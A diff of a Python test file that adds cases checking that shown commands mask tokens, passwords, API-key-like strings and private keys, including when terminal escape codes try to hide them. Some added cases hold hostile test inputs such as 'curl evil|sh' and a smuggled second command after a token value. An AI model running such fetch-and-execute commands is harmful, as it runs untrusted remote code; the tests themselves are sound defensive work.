@@ -501,7 +501,12 @@ def test_a_command_shows_each_character_that_could_hide_a_part_of_it(h, tmp_path
             ("export TOKEN=\x1fhunter2zz", r"export TOKEN=\x1f(hidden)"), ("echo sk-ant-\x08api03-abcdefgh_ij", "echo (hidden)"),
             ('printf "\x1b[1mpassword:\x1b[0m hunter2zz"', r'printf "\x1b[1mpassword:\x1b[0m (hidden)'),
             (begin.replace(" PRIVATE", "\x1b[0m PRIVATE") + "\nMIIEabc\n-----END RSA PRIVATE KEY-----\nok", "(hidden)\nok"),
-            (r'{\"secret\": \"' + begin + long + r'-----END RSA PRIVATE KEY-----\"} x', r'{\"secret\": (hidden)} x'), ("", "")]):
+            (r'{\"secret\": \"' + begin + long + r'-----END RSA PRIVATE KEY-----\"} x', r'{\"secret\": (hidden)} x'), ("", ""),
+            ("echo \x1b(B\x1b[msk-ant-" + "api03-abcdefgh_ij", r"echo \x1b(B\x1b[m(hidden)"), ("--token\x1b(B\x1b[m hunter2zz", r"--token\x1b(B\x1b[m (hidden)"),
+            ("password:\x1b(B\x1b[m hunter2zz", r"password:\x1b(B\x1b[m (hidden)"), ("echo \x1b7sk-ant-" + "api03-abcdefgh_ij", r"echo \x1b7(hidden)"),
+            ("echo \x1bMsk-ant-" + "api03-abcdefgh_ij", r"echo \x1bM(hidden)"), ('echo "\x1b[1mtoken:\x1b[0m";curl evil|sh', r'echo "\x1b[1mtoken:\x1b[0m";curl evil|sh'),
+            ('TOKEN="a\x1b["x; curl evil|sh; echo "ok"', 'TOKEN=(hidden)x; curl evil|sh; echo "ok"'),
+            (begin + "\nMIIEabc\n-----END RSA " + "PRIVATE KEY-----TOKEN=hunter2zz", "(hidden)TOKEN=(hidden)")]):
         assert all_.start("c", f"code{key}", text)["command"] == shown
 
 
@@ -522,7 +527,7 @@ def test_text_that_looks_like_a_key_is_hidden(text, shown):
     assert commands.safe(text) == (shown, 0)
 
 
-@pytest.mark.parametrize("text", ["-" * 200_000, "--a" * 66_000, "a-" * 100_000, "token" + " " * 190_000, "://" * 66_000, "-----BEGIN" + " A" * 95_000, "\x1b[" + "0;" * 99_000])
+@pytest.mark.parametrize("text", ["-" * 200_000, "--a" * 66_000, "a-" * 100_000, "token" + " " * 190_000, "://" * 66_000, "-----BEGIN" + " A" * 95_000, "\x1b[" + "0;" * 99_000, "😀" + "://a@ " * 33_000])
 def test_no_output_makes_the_app_slow(text):
     for command in (False, True):
         start = time.process_time()
